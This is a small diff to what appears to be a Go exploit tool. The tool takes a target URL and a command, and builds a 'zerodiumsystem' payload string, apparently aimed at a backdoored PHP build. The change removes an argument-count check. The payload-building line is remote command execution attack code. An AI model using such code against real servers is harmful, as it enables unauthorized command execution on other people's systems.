@@ -41,11 +41,6 @@ func main() {
 		log.Fatal("You must provide -u <url>")
 	}
 
-	if len(os.Args) != 5 {
-		fmt.Printf("Number of flags(2) and args(2) provide does not equal 4: %v", os.Args)
-		os.Exit(1)
-	}
-
 	payloadBuilder := strings.Builder{}
 	payloadBuilder.WriteString("zerodiumsystem('" + cmd + "');")
 
